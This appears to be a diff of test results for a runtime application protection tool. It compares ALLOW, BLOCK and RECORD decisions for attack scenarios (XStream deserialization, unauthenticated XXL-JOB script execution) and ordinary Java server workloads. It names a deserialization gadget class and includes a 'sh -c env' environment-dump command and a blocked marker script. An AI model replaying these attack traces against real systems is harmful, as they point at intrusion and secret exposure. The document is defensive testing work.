   1 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | javashell
       [sh, -c, env]
@@ -909,22 +909,22 @@ attacks/xstream-1.4.15-java8: 25 of 34 operations, 21 kinds, notices 176 breakag
       [javax.naming.ldap.Rdn$RdnEntry]
       decided by: javax.naming.ldap.Rdn
 
-attacks/xstream-1.4.16-java8: 26 of 36 operations, 22 kinds, notices 173 breakages
+attacks/xstream-1.4.16-java8: 26 of 36 operations, 22 kinds, notices 182 breakages
   Connect ALLOW 2, Create BLOCK 1, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 3, UseFile ALLOW 17
   1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
       [javax.naming.ldap.Rdn$RdnEntry]
       decided by: javax.naming.ldap.Rdn
 
-attacks/xxljob-unacc-java8: 28 of 38 operations, 22 kinds, notices 196 breakages
+attacks/xxljob-unacc-java8: 28 of 38 operations, 22 kinds, notices 216 breakages
   Connect ALLOW 2, Load ALLOW 2, Resolve ALLOW 1, Start BLOCK 1, UseFile ALLOW 22
   1 x Start bash SCRIPT for NOT_KNOWN NEAR | BLOCK RUN_SCRIPT OUTSIDE | com.xxl.job.core.util.ScriptUtil
       [bash, /var/log/xxl-job/gluesource/1_N.sh, demoJobHandler, 0, 0, touch /tmp/ohmyrasp-xxljob-success]
       decided by: touch /tmp/ohmyrasp-xxljob-success
 
-everyday/activemq: 129 of 557 operations, 83 kinds, notices 231 breakages
+everyday/activemq: 129 of 557 operations, 83 kinds, notices 230 breakages
   Connect ALLOW 54, Evaluate ALLOW 9, Include ALLOW 2, Load ALLOW 2, Resolve ALLOW 5, Serve ALLOW 3, UseFile ALLOW 54
 
-everyday/camunda: 119 of 1704 operations, 65 kinds, notices 652 breakages
+everyday/camunda: 119 of 1704 operations, 65 kinds, notices 550 breakages
   Assign ALLOW 2, Connect ALLOW 15, Connect RECORD 1, Database ALLOW 2, Evaluate ALLOW 17, Evaluate RECORD 6, Include ALLOW 6, Query ALLOW 37, Resolve ALLOW 2, Serve ALLOW 8, UseFile ALLOW 23
   1 x Connect http for LET_IN FAR in SCRIPT from outside | RECORD CONNECT_PRIVATE OUTSIDE | Script2
       [http://shop.camunda.example/stock]
@@ -936,7 +936,7 @@ everyday/camunda: 119 of 1704 operations, 65 kinds, notices 652 breakages
       [${S(response).prop("status").stringValue()}]
       decided by: ${S(response).prop("status").stringValue()}
 
-everyday/cloudbeaver: 165 of 963 operations, 103 kinds, notices 508 breakages
+everyday/cloudbeaver: 165 of 963 operations, 103 kinds, notices 507 breakages
   Connect ALLOW 40, Connect RECORD 2, Database ALLOW 4, Evaluate ALLOW 4, Query ALLOW 35, Query RECORD 5, Resolve ALLOW 3, Serve ALLOW 2, UseFile ALLOW 70
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.postgresql.core.PGStream
       [tcp://10.N.0.12:N]
@@ -945,7 +945,7 @@ everyday/cloudbeaver: 165 of 963 operations, 103 kinds, notices 508 breakages
       [select * from goods]
       decided by: select * from goods
 
-everyday/dataease: 133 of 2858 operations, 78 kinds, notices 610 breakages
+everyday/dataease: 133 of 2858 operations, 78 kinds, notices 637 breakages
   Connect ALLOW 10, Connect RECORD 3, Database ALLOW 5, Evaluate ALLOW 3, Load ALLOW 2, Query ALLOW 44, Query RECORD 6, Resolve ALLOW 5, Serve ALLOW 8, UseFile ALLOW 47
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://10.N.0.25:80]
@@ -960,7 +960,7 @@ everyday/dataease: 133 of 2858 operations, 78 kinds, notices 610 breakages
       [SELECT * FROM ( select customer, sum(cups) as cups, max(day) as last_day from orders where tea like '%green%' and (cups > 1 or customer in ...
       decided by: select customer, sum(cups) as cups, max(day) as last_day from orders where tea l...
 
-everyday/dependencytrack: 214 of 3019 operations, 119 kinds, notices 764 breakages
+everyday/dependencytrack: 214 of 3019 operations, 119 kinds, notices 552 breakages
   Connect ALLOW 86, Connect RECORD 5, Database ALLOW 1, Evaluate ALLOW 2, Evaluate RECORD 1, Load ALLOW 1, Query ALLOW 63, Resolve ALLOW 11, Serve ALLOW 4, UseFile ALLOW 40
   4 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | io.micrometer.java11.instrument.binder.jdk.MicrometerHttpClient
       [http://store.dependencytrack.example/maven/com/example/tea/cups/maven-metadata.xml]
@@ -972,7 +972,7 @@ everyday/dependencytrack: 214 of 3019 operations, 119 kinds, notices 764 breakag
       [{ "text": "{{ notification.title | escape(strategy='json') }}: {{ notification.content | escape(strategy='json') }}", {% if notification.le...
       decided by: { "text": "{{ notification.title | escape(strategy='json') }}: {{ notification.c...
 
-everyday/dolphinscheduler: 237 of 3103 operations, 141 kinds, notices 1052 breakages
+everyday/dolphinscheduler: 237 of 3103 operations, 141 kinds, notices 1089 breakages
   Connect ALLOW 66, Connect RECORD 4, Database ALLOW 4, Evaluate ALLOW 8, Load ALLOW 1, Query ALLOW 47, Query RECORD 1, Resolve ALLOW 8, Serve ALLOW 5, Start ALLOW 3, Start RECORD 2, UseFile ALLOW 85, UseFile RECORD 3
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | okhttp3.internal.platform.Platform
       [tcp://10.N.0.19:80]
@@ -990,7 +990,7 @@ everyday/dolphinscheduler: 237 of 3103 operations, 141 kinds, notices 1052 break
       [/tmp/dolphinscheduler/exec/process/1/1.sh, #!/bin/bash BASEDIR=$(cd `dirname $0`; pwd) cd $BASEDIR #!/bin/bash echo "clean up for O'Brien &...
       decided by: #!/bin/bash echo "clean up for O'Brien & Sons, $(date +%Y) and `uname`" df -h | ...
 
-everyday/druid: 347 of 3499 operations, 184 kinds, notices 718 breakages
+everyday/druid: 347 of 3499 operations, 184 kinds, notices 714 breakages
   Connect ALLOW 107, Connect RECORD 1, Database ALLOW 8, Evaluate ALLOW 5, Evaluate RECORD 5, Load ALLOW 4, Query ALLOW 31, Resolve ALLOW 15, Serve ALLOW 12, Start ALLOW 2, UseFile ALLOW 157
   1 x Connect http for NOT_KNOWN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.druid.data.input.impl.HttpEntity
       [http://shop.druid.example/orders.json]
@@ -1011,7 +1011,7 @@ everyday/druid: 347 of 3499 operations, 184 kinds, notices 718 breakages
       [select * from SYS.SYSTABLES where tablename = ?]
       decided by: select * from SYS.SYSTABLES where tablename = ?
 
-everyday/elasticsearch: 187 of 10958 operations, 114 kinds, notices 385 breakages
+everyday/elasticsearch: 187 of 10958 operations, 114 kinds, notices 394 breakages
   Connect ALLOW 47, Connect RECORD 2, Evaluate ALLOW 4, Evaluate RECORD 7, Load ALLOW 4, Resolve ALLOW 5, Start ALLOW 1, UseFile ALLOW 117
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://till.elasticsearch.example:80]
@@ -1023,7 +1023,7 @@ everyday/elasticsearch: 187 of 10958 operations, 114 kinds, notices 385 breakage
       [{{#toJson}}ctx.payload{{/toJson}}]
       decided by: {{#toJson}}ctx.payload{{/toJson}}
 
-everyday/flink: 212 of 1020 operations, 131 kinds, notices 148 breakages
+everyday/flink: 212 of 1020 operations, 131 kinds, notices 149 breakages
   Connect ALLOW 46, Evaluate ALLOW 3, Load ALLOW 2, Load RECORD 5, Resolve ALLOW 17, UseFile ALLOW 139
   4 x Load SENT for NOT_KNOWN FAR | RECORD RUN_SCRIPT OUTSIDE | org.apache.flink.util.MutableURLClassLoader
       [/tmp/flink-web-Nc-e79c-49d9-85f7-bNbN/flink-web-upload/14aaaef5-dN-N-Na-e7b9f3eNe_TopSpeedWindowing.jar]
@@ -1032,7 +1032,7 @@ everyday/flink: 212 of 1020 operations, 131 kinds, notices 148 breakages
       [/tmp/jm_d77dNeNf3aNb9c2c9d3ac28f9/blobStorage/job_cbNf5bNf65f1adNe0f2/blob_p-NaNa8aNb51c0eeb6bNb4c1ee-4c7bfcNa8faNf8b71ff8]
       decided by: /tmp/jm_d77dNeNf3aNb9c2c9d3ac28f9/blobStorage/job_cbNf5bNf65f1adNe0f2/blob_p-NaN...
 
-everyday/flowable: 173 of 1538 operations, 104 kinds, notices 610 breakages
+everyday/flowable: 173 of 1538 operations, 104 kinds, notices 641 breakages
   Connect ALLOW 58, Connect RECORD 2, Database ALLOW 3, Evaluate ALLOW 8, Evaluate RECORD 3, Include ALLOW 4, Load ALLOW 1, Query ALLOW 31, Resolve ALLOW 6, Serve ALLOW 6, UseFile ALLOW 51
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.hc.core5.reactor.SingleCoreIOReactor
       [tcp://10.N.0.4:80]
@@ -1044,7 +1044,7 @@ everyday/flowable: 173 of 1538 operations, 104 kinds, notices 610 breakages
       [#{name.startsWith("O'")}]
       decided by: name.startsWith("O'")
 
-everyday/geoserver: 337 of 3127 operations, 199 kinds, notices 952 breakages
+everyday/geoserver: 337 of 3127 operations, 199 kinds, notices 784 breakages
   Connect ALLOW 82, Connect RECORD 4, Database ALLOW 2, Evaluate ALLOW 2, Include ALLOW 1, Load ALLOW 7, Query ALLOW 35, Query RECORD 2, Resolve ALLOW 10, Serve ALLOW 3, Start ALLOW 1, UseFile ALLOW 188
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://10.N.0.14:80]
@@ -1059,7 +1059,7 @@ everyday/geoserver: 337 of 3127 operations, 199 kinds, notices 952 breakages
       [select * from (select id, name, size * 2 as twice, geom from places where state = 'open' and size < N ) as "vtable" where 1 = 0]
       decided by: select id, name, size * 2 as twice, geom from places where state = 'open' and si...
 
-everyday/gitbucket: 244 of 11665 operations, 142 kinds, notices 840 breakages
+everyday/gitbucket: 244 of 11665 operations, 142 kinds, notices 759 breakages
   Assign ALLOW 2, Connect ALLOW 41, Connect RECORD 2, Database ALLOW 2, Query ALLOW 32, Query RECORD 8, Resolve ALLOW 4, Serve ALLOW 7, Show ALLOW 10, Start ALLOW 1, UseFile ALLOW 135
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://hook.gitbucket.example:80]
@@ -1074,13 +1074,13 @@ everyday/gitbucket: 244 of 11665 operations, 142 kinds, notices 840 breakages
       [SELECT USER_NAME, MAIL_ADDRESS FROM ACCOUNT WHERE FULL_NAME LIKE '%O''Brien%' -- who is it?]
       decided by: SELECT USER_NAME, MAIL_ADDRESS FROM ACCOUNT WHERE FULL_NAME LIKE '%O''Brien%' --...
 
-everyday/guacamole: 139 of 2451 operations, 91 kinds, notices 642 breakages
+everyday/guacamole: 139 of 2451 operations, 91 kinds, notices 501 breakages
   Connect ALLOW 37, Connect RECORD 1, Database ALLOW 1, Include ALLOW 1, Load ALLOW 2, Query ALLOW 21, Resolve ALLOW 4, Serve ALLOW 3, UseFile ALLOW 69
   1 x Connect tcp for NOT_KNOWN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.guacamole.net.InetGuacamoleSocket
       [tcp://guacd.guacamole.example:N]
       decided by: guacd.guacamole.example
 
-everyday/halo: 173 of 1650 operations, 112 kinds, notices 389 breakages
+everyday/halo: 173 of 1650 operations, 112 kinds, notices 387 breakages
   Connect ALLOW 48, Connect RECORD 2, Database ALLOW 1, Evaluate ALLOW 6, Evaluate RECORD 3, Load ALLOW 5, Load RECORD 1, Query ALLOW 4, Resolve ALLOW 5, Start ALLOW 1, UseFile ALLOW 97
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.eclipse.angus.mail.util.SocketFetcher
       [tcp://10.N.0.7:25]
@@ -1092,7 +1092,7 @@ everyday/halo: 173 of 1650 operations, 112 kinds, notices 389 breakages
       [/root/.halo2/plugins/company-page-1.0.0.jar]
       decided by: /root/.halo2/plugins/company-page-1.0.0.jar
 
-everyday/hertzbeat: 227 of 1482 operations, 155 kinds, notices 568 breakages
+everyday/hertzbeat: 227 of 1482 operations, 155 kinds, notices 555 breakages
   Connect ALLOW 92, Connect RECORD 6, Database ALLOW 8, Evaluate ALLOW 6, Evaluate RECORD 1, Load ALLOW 3, Load RECORD 1, Query ALLOW 43, Query RECORD 1, Resolve ALLOW 9, Serve ALLOW 8, UseFile ALLOW 49
   2 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE |
       [http://10.N.0.3/hook]
@@ -1116,7 +1116,7 @@ everyday/hertzbeat: 227 of 1482 operations, 155 kinds, notices 568 breakages
       [with teas as (select kind, count(*) as cups from orders group by kind) select * from teas where cups > 1; ]
       decided by: with teas as (select kind, count(*) as cups from orders group by kind) select * ...
 
-everyday/jenkins: 465 of 9689 operations, 263 kinds, notices 901 breakages
+everyday/jenkins: 465 of 9689 operations, 263 kinds, notices 931 breakages
   Connect ALLOW 119, Connect RECORD 6, Evaluate ALLOW 46, Evaluate RECORD 5, Load ALLOW 3, Query ALLOW 3, Resolve ALLOW 12, Serve ALLOW 5, Show ALLOW 2, Start ALLOW 12, Start RECORD 8, UseFile ALLOW 242, UseFile RECORD 2
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.trilead.ssh2.transport.TransportManager
       [tcp://10.N.0.21:22]
@@ -1149,7 +1149,7 @@ everyday/jenkins: 465 of 9689 operations, 263 kinds, notices 901 breakages
       [/var/jenkins_home/plugins/greenballs/WEB-INF, WEB-INF]
       decided by: WEB-INF
 
-everyday/jetty: 122 of 383 operations, 80 kinds, notices 254 breakages
+everyday/jetty: 122 of 383 operations, 80 kinds, notices 244 breakages
   Connect ALLOW 29, Evaluate ALLOW 3, Include ALLOW 1, Serve ALLOW 12, UseFile ALLOW 77
 
 everyday/kafkaui: 46 of 86 operations, 35 kinds, notices 251 breakages
@@ -1161,7 +1161,7 @@ everyday/kafkaui: 46 of 86 operations, 35 kinds, notices 251 breakages
       [tcp://10.N.0.20:N]
       decided by: 10.N.0.20:N
 
-everyday/kestra: 222 of 1916 operations, 127 kinds, notices 943 breakages
+everyday/kestra: 222 of 1916 operations, 127 kinds, notices 882 breakages
   Connect ALLOW 53, Connect RECORD 2, Database ALLOW 4, Evaluate ALLOW 4, Evaluate RECORD 2, Load ALLOW 5, Query ALLOW 24, Query RECORD 1, Resolve ALLOW 16, Start ALLOW 1, Start RECORD 6, UseFile ALLOW 104
   1 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | okhttp3.internal.platform.Platform
       [tcp://10.N.0.7:80]
@@ -1179,7 +1179,7 @@ everyday/kestra: 222 of 1916 operations, 127 kinds, notices 943 breakages
       [/bin/sh, -c, set -e echo "tea for $SHOP" > tea.txt date +%Y sh scripts/hello.sh "4" wc -l < list.csv echo '::{"outputs":{"count":4}}::' ]
       decided by: echo "tea for $SHOP" > tea.txt date +%Y sh scripts/hello.sh "4" wc -l < list.csv...
 
-everyday/keycloak: 215 of 4780 operations, 134 kinds, notices 470 breakages
+everyday/keycloak: 215 of 4780 operations, 134 kinds, notices 407 breakages
   Connect ALLOW 101, Connect RECORD 6, Database ALLOW 2, Query ALLOW 22, Query RECORD 2, Resolve ALLOW 16, UseFile ALLOW 66
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://10.N.0.21:80]
@@ -1194,7 +1194,7 @@ everyday/keycloak: 215 of 4780 operations, 134 kinds, notices 470 breakages
       [(&(|(uid=fry)(uid=leela))(objectclass=inetOrgPerson))]
       decided by: (|(uid=fry)(uid=leela))
 
-everyday/liferay: 1113 of 150499 operations, 664 kinds, notices 1089 breakages
+everyday/liferay: 1113 of 150499 operations, 664 kinds, notices 995 breakages
   Assign ALLOW 3, Connect ALLOW 423, Connect RECORD 7, Database ALLOW 1, Evaluate ALLOW 6, Evaluate RECORD 4, Include ALLOW 6, Load ALLOW 6, Load RECORD 1, Query ALLOW 102, Query RECORD 2, Resolve ALLOW 18, Serve ALLOW 48, Show ALLOW 53, Start ALLOW 6, Start RECORD 1, UseFile ALLOW 424, UseFile RECORD 2
   1 x Connect http for LET_IN FAR in SCRIPT from outside | RECORD CONNECT_PRIVATE OUTSIDE | Script1
       [http://stock.liferay.example/count?cups=3]
@@ -1233,7 +1233,7 @@ everyday/liferay: 1113 of 150499 operations, 664 kinds, notices 1089 breakages
       [/opt/liferay/tomcat/temp/notes.txt]
       decided by: /opt/liferay/tomcat/temp/notes.txt
 
-everyday/logstash: 107 of 3041 operations, 63 kinds, notices 342 breakages
+everyday/logstash: 107 of 3041 operations, 63 kinds, notices 343 breakages
   Connect ALLOW 40, Database ALLOW 1, Evaluate ALLOW 4, Load ALLOW 3, Query ALLOW 3, Resolve ALLOW 6, Start ALLOW 3, UseFile ALLOW 47
   2 x Load LIBRARY in SCRIPT | ALLOW LOAD_CODE CONTENT | com.kenai.jffi.internal.StubLoader
       [/tmp/jffiN.so]
@@ -1266,7 +1266,7 @@ everyday/logstash: 107 of 3041 operations, 63 kinds, notices 342 breakages
       [/tmp/jffiN.so]
       decided by: /tmp/jffiN.so
 
-everyday/metabase: 130 of 15528 operations, 98 kinds, notices 742 breakages
+everyday/metabase: 130 of 15528 operations, 98 kinds, notices 595 breakages
   Connect ALLOW 45, Connect RECORD 1, Database ALLOW 21, Load ALLOW 1, Query ALLOW 15, Query RECORD 9, Resolve ALLOW 4, UseFile ALLOW 34
   1 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.postgresql.core.PGStream
       [tcp://10.N.0.10:N]
@@ -1278,7 +1278,7 @@ everyday/metabase: 130 of 15528 operations, 98 kinds, notices 742 breakages
       [-- Metabase:: userID: 1 queryType: native queryHash: Nc5fNac87beNcaNa4fNceNfcNc86bca39e8fN accountID: 0dN-3c12-Nc-8c57-fe3dcbd5fN context: ...
       decided by: select datname, pg_database_size(datname) as size from pg_database where datname...
 
-everyday/mirth: 309 of 2277 operations, 200 kinds, notices 1197 breakages
+everyday/mirth: 309 of 2277 operations, 200 kinds, notices 1128 breakages
   Connect ALLOW 94, Connect RECORD 9, Database ALLOW 10, Evaluate ALLOW 6, Evaluate RECORD 8, Include ALLOW 2, Load ALLOW 1, Query ALLOW 50, Query RECORD 6, Resolve ALLOW 12, Serve ALLOW 4, Start ALLOW 1, Start RECORD 1, UseFile ALLOW 105
   2 x Connect http for LET_IN FAR in SCRIPT | RECORD CONNECT_PRIVATE OUTSIDE | org.mozilla.javascript.MemberBox
       [http://10.N.0.12/label?size=3]
@@ -1320,19 +1320,19 @@ everyday/mirth: 309 of 2277 operations, 200 kinds, notices 1197 breakages
       [date, +%Y]
       decided by: date +%Y
 
-everyday/nacos: 134 of 546 operations, 82 kinds, notices 417 breakages
+everyday/nacos: 134 of 546 operations, 82 kinds, notices 434 breakages
   Connect ALLOW 5, Connect RECORD 2, Database ALLOW 2, Load ALLOW 7, Query ALLOW 34, Resolve ALLOW 6, Serve ALLOW 10, Start ALLOW 1, UseFile ALLOW 67
   2 x Connect tcp for NOT_KNOWN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.impl.nio.reactor.DefaultConnectingIOReactor
       [tcp://shop.nacos.example:80]
       decided by: shop.nacos.example
 
-everyday/neo4j: 139 of 4071 operations, 92 kinds, notices 338 breakages
+everyday/neo4j: 139 of 4071 operations, 92 kinds, notices 331 breakages
   Connect ALLOW 35, Connect RECORD 2, Load ALLOW 4, Resolve ALLOW 8, Serve ALLOW 2, Start ALLOW 2, UseFile ALLOW 86
   2 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.neo4j.kernel.impl.security.WebURLAccessRule
       [http://10.N.0.3/colours.csv]
       decided by: http://10.N.0.3/colours.csv
 
-everyday/nexus: 398 of 11173 operations, 250 kinds, notices 631 breakages
+everyday/nexus: 398 of 11173 operations, 250 kinds, notices 634 breakages
   Assign ALLOW 6, Connect ALLOW 122, Connect RECORD 4, Database ALLOW 2, Evaluate ALLOW 1, Load ALLOW 1, Query ALLOW 33, Query RECORD 2, Resolve ALLOW 6, Serve ALLOW 6, Show ALLOW 2, Start ALLOW 1, UseFile ALLOW 212
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
       [tcp://10.N.0.4:80]
@@ -1344,7 +1344,7 @@ everyday/nexus: 398 of 11173 operations, 250 kinds, notices 631 breakages
       [(&(objectClass=inetOrgPerson)(uid=*)((|(uid=fry)(uid=leela))))]
       decided by: (|(uid=fry)(uid=leela))
 
-everyday/nifi: 316 of 15447 operations, 226 kinds, notices 917 breakages
+everyday/nifi: 316 of 15447 operations, 226 kinds, notices 832 breakages
   Connect ALLOW 92, Connect RECORD 4, Database ALLOW 2, Evaluate ALLOW 2, Evaluate RECORD 1, Include ALLOW 2, Load ALLOW 3, Load RECORD 2, Query ALLOW 6, Query RECORD 1, Resolve ALLOW 9, Serve ALLOW 5, Start ALLOW 2, Start RECORD 2, UseFile ALLOW 183
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | okhttp3.internal.platform.Platform
       [tcp://10.N.0.10:80]
@@ -1374,7 +1374,7 @@ everyday/nifi: 316 of 15447 operations, 226 kinds, notices 917 breakages
       [sh, -c, tr a-z A-Z | head -c N]
       decided by: tr a-z A-Z | head -c N
 
-everyday/ofbiz: 448 of 5855 operations, 254 kinds, notices 800 breakages
+everyday/ofbiz: 448 of 5855 operations, 254 kinds, notices 802 breakages
   Connect ALLOW 135, Connect RECORD 1, Database ALLOW 4, Evaluate ALLOW 54, Evaluate RECORD 2, Include ALLOW 5, Load ALLOW 2, Query ALLOW 50, Query RECORD 7, Resolve ALLOW 4, Serve ALLOW 6, Show ALLOW 38, UseFile ALLOW 140
   1 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.sun.mail.util.SocketFetcher
       [tcp://10.N.0.4:25]
@@ -1392,7 +1392,7 @@ everyday/ofbiz: 448 of 5855 operations, 254 kinds, notices 800 breakages
       [SELECT PRODUCT_ID, PRODUCT_NAME FROM PRODUCT WHERE PRODUCT_NAME LIKE '%Brien''s%' ORDER BY 1]
       decided by: SELECT PRODUCT_ID, PRODUCT_NAME FROM PRODUCT WHERE PRODUCT_NAME LIKE '%Brien''s%...
 
-everyday/openfire: 202 of 745 operations, 130 kinds, notices 621 breakages
+everyday/openfire: 202 of 745 operations, 130 kinds, notices 606 breakages
   Connect ALLOW 40, Connect RECORD 6, Database ALLOW 9, Evaluate ALLOW 13, Load RECORD 1, Query ALLOW 29, Resolve ALLOW 9, Serve ALLOW 9, Show ALLOW 15, UseFile ALLOW 70, UseFile RECORD 1
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.sun.mail.util.SocketFetcher
       [tcp://10.N.0.14:25]
@@ -1410,7 +1410,7 @@ everyday/openfire: 202 of 745 operations, 130 kinds, notices 621 breakages
       [/usr/local/openfire/plugins/search/web/WEB-INF, WEB-INF]
       decided by: WEB-INF
 
-everyday/openhab: 314 of 4259 operations, 209 kinds, notices 537 breakages
+everyday/openhab: 314 of 4259 operations, 209 kinds, notices 546 breakages
   Connect ALLOW 96, Connect RECORD 3, Evaluate ALLOW 1, Evaluate RECORD 1, Include ALLOW 1, Load ALLOW 3, Resolve ALLOW 22, Serve ALLOW 5, Start ALLOW 2, Start RECORD 1, UseFile ALLOW 179
   1 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.openhab.core.addon.marketplace.internal.json.JsonAddonService
       [http://store.openhab.example/addons.json]
@@ -1428,13 +1428,13 @@ everyday/openhab: 314 of 4259 operations, 209 kinds, notices 537 breakages
       [sh, -c, echo it is $(date +%Y); uname]
       decided by: sh
 
-everyday/openmrs: 458 of 148753 operations, 276 kinds, notices 585 breakages
+everyday/openmrs: 458 of 148753 operations, 276 kinds, notices 441 breakages
   Connect ALLOW 142, Database ALLOW 1, Evaluate ALLOW 10, Include ALLOW 4, Load ALLOW 7, Load RECORD 1, Query ALLOW 37, Resolve ALLOW 2, Serve ALLOW 24, UseFile ALLOW 230
   1 x Load SENT for LET_IN FAR | RECORD RUN_SCRIPT OUTSIDE | org.openmrs.module.ModuleClassLoader
       [/openmrs/data/.openmrs-lib-cache/greeting/greeting.jar]
       decided by: /openmrs/data/.openmrs-lib-cache/greeting/greeting.jar
 
-everyday/openrefine: 181 of 830 operations, 113 kinds, notices 1132 breakages
+everyday/openrefine: 181 of 830 operations, 113 kinds, notices 959 breakages
   Connect ALLOW 48, Connect BLOCK 1, Connect RECORD 3, Database ALLOW 1, Evaluate ALLOW 6, Evaluate RECORD 4, Load ALLOW 1, Load RECORD 1, Query RECORD 3, Resolve ALLOW 4, Serve ALLOW 3, Start ALLOW 1, UseFile ALLOW 100, UseFile RECORD 5
   1 x Connect tcp for NOT_KNOWN FAR | BLOCK CONNECT_PRIVATE OUTSIDE | org.apache.hc.client5.http.impl.io.DefaultHttpClientConnectionOperator
       [tcp://10.N.0.8:80]
@@ -1467,7 +1467,7 @@ everyday/openrefine: 181 of 830 operations, 113 kinds, notices 1132 breakages
       [/tmp/jffiN.so]
       decided by: /tmp/jffiN.so
 
-everyday/opensearch: 241 of 9769 operations, 174 kinds, notices 262 breakages
+everyday/opensearch: 241 of 9769 operations, 174 kinds, notices 261 breakages
   Connect ALLOW 111, Evaluate ALLOW 4, Evaluate RECORD 3, Load ALLOW 4, Resolve ALLOW 5, Start ALLOW 1, UseFile ALLOW 113
   2 x Evaluate SCRIPT for NOT_KNOWN FAR | RECORD WRITE_CODE OUTSIDE | org.opensearch.painless.PainlessScriptEngine
       [ctx.twice = ctx.size * params.n; if (ctx.name.contains('Tea')) { ctx.kind = 'tea' }]
@@ -1476,25 +1476,25 @@ everyday/opensearch: 241 of 9769 operations, 174 kinds, notices 262 breakages
       [O'Brien says {{name}}]
       decided by: O'Brien says {{name}}
 
-everyday/payara: 490 of 5496 operations, 327 kinds, notices 460 breakages
+everyday/payara: 490 of 5496 operations, 327 kinds, notices 504 breakages
   Assign ALLOW 2, Connect ALLOW 195, Evaluate ALLOW 20, Include ALLOW 3, Load ALLOW 2, Query ALLOW 3, Resolve ALLOW 22, Serve ALLOW 4, Show ALLOW 10, Start ALLOW 1, UseFile ALLOW 226, UseFile RECORD 2
   2 x UseFile WRITE TO_RUN for LET_IN FAR | RECORD DEPLOY OUTSIDE | com.sun.enterprise.deploy.shared.FileArchive
       [/opt/payara/appserver/glassfish/domains/domain1/applications/tea/WEB-INF, WEB-INF]
       decided by: WEB-INF
 
-everyday/plantuml: 129 of 1943 operations, 87 kinds, notices 425 breakages
+everyday/plantuml: 129 of 1943 operations, 87 kinds, notices 400 breakages
   Connect ALLOW 46, Connect RECORD 1, Evaluate ALLOW 1, Include ALLOW 4, Load ALLOW 1, Resolve ALLOW 4, Serve ALLOW 8, Start ALLOW 2, UseFile ALLOW 62
   1 x Connect tcp for NOT_KNOWN FAR | RECORD CONNECT_PRIVATE OUTSIDE | net.sourceforge.plantuml.servlet.SafeHttpClient
       [tcp://shop.plantuml.example:80]
       decided by: p://shop.plantuml.example
 
-everyday/rocketmq: 35 of 227 operations, 21 kinds, notices 238 breakages
+everyday/rocketmq: 35 of 227 operations, 21 kinds, notices 242 breakages
   Connect ALLOW 4, Connect RECORD 2, Load ALLOW 2, Resolve ALLOW 2, Serve ALLOW 6, UseFile ALLOW 19
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | io.netty.util.internal.SocketUtils
       [tcp://10.N.0.14:N]
       decided by: 10.N.0.14:N
 
-everyday/rundeck: 239 of 1807 operations, 137 kinds, notices 764 breakages
+everyday/rundeck: 239 of 1807 operations, 137 kinds, notices 895 breakages
   Assign ALLOW 3, Connect ALLOW 22, Connect RECORD 3, Database ALLOW 2, Evaluate ALLOW 10, Load ALLOW 1, Query ALLOW 44, Resolve ALLOW 8, Serve ALLOW 9, Start ALLOW 4, Start RECORD 6, UseFile ALLOW 127
   1 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | net.schmizz.sshj.SocketClient
       [tcp://10.N.0.10:N]
@@ -1509,28 +1509,28 @@ everyday/rundeck: 239 of 1807 operations, 137 kinds, notices 764 breakages
       [/bin/sh, -c, echo open; ls -la / | head -3 && date +%Y]
       decided by: echo open; ls -la / | head -3 && date +%Y
 
-everyday/sentinel: 48 of 67 operations, 32 kinds, notices 252 breakages
+everyday/sentinel: 48 of 67 operations, 32 kinds, notices 258 breakages
   Connect ALLOW 5, Evaluate ALLOW 2, Load ALLOW 2, Resolve ALLOW 3, Serve ALLOW 7, UseFile ALLOW 29
   1 x Connect tcp for NOT_KNOWN NEAR | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.http.impl.nio.reactor.DefaultConnectingIOReactor
       [tcp://10.N.0.2:80]
       decided by: 10.N.0.2
 
-everyday/skywalking: 105 of 2738 operations, 69 kinds, notices 57 breakages
+everyday/skywalking: 105 of 2738 operations, 69 kinds, notices 58 breakages
   Connect ALLOW 47, Database ALLOW 1, Load ALLOW 2, Query ALLOW 12, Resolve ALLOW 7, UseFile ALLOW 36
 
